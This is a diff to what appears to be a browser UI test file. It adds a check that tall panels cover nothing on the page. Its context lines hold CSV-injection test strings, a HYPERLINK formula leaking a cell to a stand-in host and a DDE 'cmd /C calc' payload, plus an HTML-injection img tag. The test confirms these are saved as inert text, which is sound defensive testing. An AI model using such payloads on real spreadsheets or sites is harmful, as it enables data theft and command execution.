@@ -138,6 +138,15 @@ await expecting(/ignored a message: tables/, async () => {
   check(text === `"'=HYPERLINK(""http://x.example/?""&A1)",'+1+cmd|' /C calc'!A0,'-2+3,'@SUM(1),'\t=1\n-2.5,-,+4e-3,a=b,-7`, "a word that would be a formula is saved as a word, a number and any other as it is", text);
 }
 
+// ---- its height: as tall as it may say, a panel stays in the left bar, over nothing of the image, the header or the boxes' own heads
+{
+  const at = () => look(page, () => ["#scroller", "#logo", "#analysis-dl"].map((sel) => { const b = document.querySelector(sel).getBoundingClientRect(); return document.elementFromPoint(b.x + b.width / 2, b.y + b.height / 2)?.closest(sel) ? sel : "covered"; }).join());
+  const was = await at();
+  for (const which of [sums, tasks]) await says(which, "size", { h: 1e5 });
+  check(!was.includes("covered") && await at() === was, "a panel as tall as it may say covers nothing of the page's", await at());
+  for (const which of [sums, tasks]) await says(which, "size", { h: 40 });
+}
+
 // ---- its words: markup in every text it may send is read as it is written, and makes no element of the page's
 {
   const X = '<img class=made src=https://x.example/a.png>', at = { x: 5, y: 5 }, asked = [];
